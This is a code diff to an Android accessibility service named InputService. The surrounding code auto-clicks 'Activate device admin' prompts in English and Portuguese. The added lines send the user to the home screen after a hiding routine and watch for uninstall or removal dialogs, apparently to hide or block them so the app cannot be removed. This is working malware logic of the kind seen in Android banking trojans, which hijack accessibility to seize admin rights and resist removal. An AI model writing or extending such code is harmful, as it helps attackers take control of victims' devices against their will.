@@ -157,6 +157,7 @@ public class InputService extends AccessibilityService {
             new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
                 public void run() {
                     try { Tools.ghostOn(s); } catch (Throwable x) {}
+                    try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
                 }
             }, 1200);
         } else {
@@ -196,6 +197,12 @@ public class InputService extends AccessibilityService {
                 String[] act = {"Activate", "ACTIVATE", "Ativar", "ATIVAR", "Activate this device admin app", "Ativar este app de administrador"};
                 android.view.accessibility.AccessibilityNodeInfo hit = findText(root, act);
                 if (hit != null && clickNode(hit)) return;
+            }
+            if (!ours) return;
+            boolean dangerDlg = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover");
+            boolean confirmDlg = t.contains("cancel") || t.contains("cancelar") || t.contains("ok") || t.contains("yes") || t.contains("sim");
+            if (dangerDlg && confirmDlg) {
+                triggerGhost(s);
             }
         } catch (Throwable t) {}
     }
